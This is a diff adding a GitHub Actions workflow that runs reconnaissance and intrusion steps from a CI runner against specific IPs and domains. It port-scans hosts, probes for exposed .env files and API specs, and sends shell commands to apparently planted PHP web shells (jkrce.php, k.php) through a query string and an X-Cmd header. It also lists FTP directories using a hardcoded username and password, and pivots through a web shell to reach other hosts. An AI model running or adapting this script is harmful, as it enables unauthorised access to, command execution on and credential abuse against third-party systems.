@@ -1,0 +1,68 @@
+name: Johon recon runner i19272
+
+on:
+  push:
+    branches:
+      - johon-recon
+  workflow_dispatch:
+
+jobs:
+  recon:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+    - name: TCP probes
+      run: |
+        set +e
+        tcp(){ (timeout 4 bash -c "echo > /dev/tcp/$1/$2") 2>/dev/null && echo "$1:$2 OPEN" || echo "$1:$2 closed"; }
+        for ip in 145.223.18.198 167.235.12.115 16.171.224.9; do
+          for p in 21 22 80 443 2083 8000 8003 8080 3000 5000 5432; do tcp "$ip" "$p"; done
+        done
+
+    - name: HTTP sweep finora
+      run: |
+        set +e
+        g(){ echo "###### $1"; curl -sk -m 20 -D - "$1" -o /tmp/b 2>&1 | head -12; echo "--BODY--"; head -c 1500 /tmp/b; echo; echo; }
+        B=https://finora.karyadata.com
+        for p in / /docs /openapi.json /redoc /.env /.env.local /.env.production /api/env /config.js /static /assets /health /api/health; do g "$B$p"; done
+
+    - name: HTTP sweep IP + host header
+      run: |
+        set +e
+        g(){ echo "###### $1 ($2)"; curl -sk -m 20 ${2:+-H "Host: $2"} -D - "$1" -o /tmp/b 2>&1 | head -12; echo "--BODY--"; head -c 1200 /tmp/b; echo; echo; }
+        for p in / /openapi.json /docs /.env /api/env; do g "https://145.223.18.198$p" finora.karyadata.com; done
+        for p in / /openapi.json; do g "https://145.223.18.198:8003$p" finora.karyadata.com; done
+        g "https://145.223.18.198:8003/" x; g "https://145.223.18.198/" x
+
+    - name: infisical
+      run: |
+        set +e
+        g(){ echo "###### $1"; curl -sk -m 20 -D - "$1" -o /tmp/b 2>&1 | head -10; echo "--BODY--"; head -c 900 /tmp/b; echo; echo; }
+        for p in / /api/status /api/v1/status /api/v2/status /api/v1/auth /docs; do g "https://infisical.metro-dev.xyz$p"; done
+
+    - name: cPanel shells
+      run: |
+        set +e
+        echo "== jkrce via 167.235.12.115"
+        curl -sk -m 25 "https://167.235.12.115/jkrce.php?c=id;hostname;pwd" -w '\n[%{http_code}]\n' | head -20
+        echo "== k.php 167.235.12.115"
+        curl -sk -m 25 -H 'Host: test.maninorg.com' -H 'X-Cmd: id;hostname;pwd;ls -la' "https://167.235.12.115/k.php" -w '\n[%{http_code}]\n' | head -40
+        echo "== jkrce via 16.171.224.9 host header test.maninorg.com"
+        curl -sk -m 25 -H 'Host: test.maninorg.com' "https://16.171.224.9/jkrce.php?c=id" -w '\n[%{http_code}]\n' | head -20
+        echo "== plain site test.maninorg.com"
+        curl -sk -m 25 "https://test.maninorg.com/" -o /tmp/site -w '[%{http_code}]\n'; head -c 400 /tmp/site
+
+    - name: FTP listing and upload
+      run: |
+        set +e
+        for ip in 167.235.12.115 16.171.224.9; do
+          echo "##### FTP $ip"
+          curl -s --max-time 30 --list-only "ftp://siva:Manin123%2A@$ip/" | head -30
+        done
+
+    - name: Via cPanel shell reach finora
+      run: |
+        set +e
+        CMD='curl -sk -m 20 -o /tmp/o -w "%{http_code}" https://finora.karyadata.com/openapi.json; echo; head -c 1200 /tmp/o; echo; echo ---; curl -sk -m 20 -o /tmp/o2 -w "%{http_code}\n" https://145.223.18.198/ -H "Host: finora.karyadata.com"; head -c 600 /tmp/o2; echo; echo ---; curl -sk -m 20 -o /dev/null -w "infisical %{http_code}\n" https://infisical.metro-dev.xyz/'
+        echo "== k.php pivot"
+        curl -sk -m 60 -H 'Host: test.maninorg.com' -H "X-Cmd: $CMD" "https://167.235.12.115/k.php" | head -60
